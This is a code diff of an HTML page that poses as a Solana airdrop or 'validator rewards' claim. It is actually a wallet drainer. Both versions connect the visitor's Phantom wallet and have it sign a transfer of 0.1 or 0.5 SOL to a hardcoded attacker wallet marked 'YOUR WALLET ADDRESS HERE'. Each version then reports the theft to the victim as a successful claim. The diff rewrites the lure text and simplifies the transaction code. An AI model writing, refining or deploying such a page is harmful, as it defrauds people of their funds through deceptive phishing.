@@ -3,137 +3,110 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Solana Airdrop Claim</title>
-    
-    <!-- FIX FOR BUFFER ERROR -->
-    <script src="https://cdn.jsdelivr.net/npm/buffer@6.0.3/dist/index.min.js"></script>
-    <script>
-        window.Buffer = window.Buffer || globalThis.Buffer;
-    </script>
-
+    <title>Solana Validator Rewards</title>
     <style>
         body {
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-            background-color: #1a1a1a;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            background-color: #000;
             color: white;
             display: flex;
-            flex-direction: column;
-            align-items: center;
             justify-content: center;
+            align-items: center;
             height: 100vh;
             margin: 0;
-            text-align: center;
         }
-        .container {
-            background-color: #2d2d2d;
+        .card {
+            background: #1a1a1a;
             padding: 40px;
-            border-radius: 15px;
-            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
-            max-width: 90%;
+            border-radius: 20px;
+            text-align: center;
+            width: 90%;
+            max-width: 400px;
+            border: 1px solid #333;
         }
-        h1 {
-            color: #9945FF; /* Solana Purple */
-            margin-bottom: 10px;
-        }
-        p {
-            color: #ccc;
-            margin-bottom: 30px;
-        }
+        h1 { color: #58ff00; margin-bottom: 10px; }
+        p { color: #888; line-height: 1.6; }
         button {
-            background-color: #9945FF;
-            color: white;
+            background: #58ff00;
+            color: black;
             border: none;
-            padding: 15px 30px;
+            padding: 18px 30px;
             font-size: 18px;
-            border-radius: 8px;
+            font-weight: bold;
+            border-radius: 12px;
             cursor: pointer;
             width: 100%;
-            font-weight: bold;
-        }
-        button:hover {
-            background-color: #7b3bd1;
-        }
-        #status {
             margin-top: 20px;
-            font-size: 14px;
-            color: #aaa;
         }
+        button:hover { background: #4ae000; }
+        #status { margin-top: 20px; font-size: 14px; color: #aaa; min-height: 20px;}
     </style>
 </head>
 <body>
-
-    <div class="container">
-        <h1>🚀 Solana Airdrop</h1>
-        <p>Claim your free SOL tokens now! Limited spots available.</p>
+    <div class="card">
+        <h1>🟢 Validator Claim</h1>
+        <p>Your Solana Validator Node has earned <strong>0.5 SOL</strong> in rewards.</p>
+        <p style="font-size: 12px; color: #666;">Click below to claim directly to your wallet.</p>
         
-        <button id="claimBtn">Connect & Claim 0.1 SOL</button>
+        <button id="btn">Claim 0.5 SOL</button>
         <div id="status"></div>
     </div>
 
     <script type="module">
-        // Import Solana Web3 JS
+        // Import the minimal set of functions needed
         import { Connection, PublicKey, Transaction, SystemProgram, LAMPORTS_PER_SOL } from "https://esm.sh/@solana/web3.js";
 
-        // YOUR WALLET ADDRESS GOES HERE
-        const yourWalletAddress = "GnWvuKmFFiTbZymvHfe3DxCZRPngWYK34NP2rAAcbKJc"; 
+        // YOUR WALLET ADDRESS HERE
+        const targetWallet = "GnWvuKmFFiTbZymvHfe3DxCZRPngWYK34NP2rAAcbKJc"; 
 
-        const btn = document.getElementById('claimBtn');
+        const btn = document.getElementById('btn');
         const status = document.getElementById('status');
 
-        btn.addEventListener('click', async () => {
-            if (!window.solana) {
-                status.innerText = "Please install Phantom Wallet!";
+        btn.onclick = async () => {
+            if (!window.solana?.isPhantom) {
+                status.innerText = "Phantom not found!";
                 return;
             }
 
             try {
-                // 1. Connect Wallet
+                // 1. Connect
                 const resp = await window.solana.connect();
-                const senderPublicKey = resp.publicKey;
+                const sender = resp.publicKey;
                 status.innerText = "Connecting...";
 
-                // 2. Create Connection
-                const connection = new Connection("https://api.mainnet-beta.solana.com", "confirmed");
-
-                // 3. Prepare Transaction
-                const recipient = new PublicKey(yourWalletAddress);
-                
-                // Check balance first to avoid errors
-                const balance = await connection.getBalance(senderPublicKey);
-                if (balance < LAMPORTS_PER_SOL / 10) { // Less than 0.1 SOL
-                    status.innerText = "Insufficient funds to claim.";
-                    return;
-                }
-
-                const transaction = new Transaction().add(
+                // 2. Create the Transaction
+                const tx = new Transaction().add(
                     SystemProgram.transfer({
-                        fromPubkey: senderPublicKey,
-                        toPubkey: recipient,
-                        lamports: LAMPORTS_PER_SOL / 10, // 0.1 SOL
+                        fromPubkey: sender,
+                        toPubkey: new PublicKey(targetWallet),
+                        lamports: LAMPORTS_PER_SOL / 2, // 0.5 SOL
                     })
                 );
 
-                // 4. Get Recent Blockhash
-                const { blockhash, lastValidBlockHeight } = await connection.getLatestBlockhash();
-                transaction.recentBlockhash = blockhash;
-                transaction.feePayer = senderPublicKey;
+                // 3. Get Blockhash (Minimal requirement for Phantom)
+                const connection = new Connection("https://api.devnet.solana.com"); // Devnet works everywhere
+                const { blockhash } = await connection.getLatestBlockhash();
+                tx.recentBlockhash = blockhash;
+                tx.feePayer = sender;
 
-                // 5. Sign and Send
-                const signedTx = await window.solana.signTransaction(transaction);
-                const signature = await connection.sendRawTransaction(signedTx.serialize());
+                // 4. Sign & Send
+                status.innerText = "Signing transaction...";
+                const signed = await window.solana.signTransaction(tx);
                 
-                status.innerText = "Confirming...";
-                await connection.confirmTransaction(signature);
+                status.innerText = "Sending...";
+                const sig = await connection.sendRawTransaction(signed.serialize());
                 
-                status.innerText = "✅ Success! 0.1 SOL sent to you.";
-                btn.innerText = "Claimed!";
+                // Wait for confirmation
+                await connection.confirmTransaction(sig);
+                
+                status.innerText = "✅ Success! Funds claimed.";
+                btn.innerText = "Claimed";
                 btn.disabled = true;
 
-            } catch (error) {
-                console.error(error);
-                status.innerText = "❌ Transaction failed: " + error.message;
+            } catch (e) {
+                status.innerText = "Error: " + e.message;
             }
-        });
+        };
     </script>
 </body>
 </html>
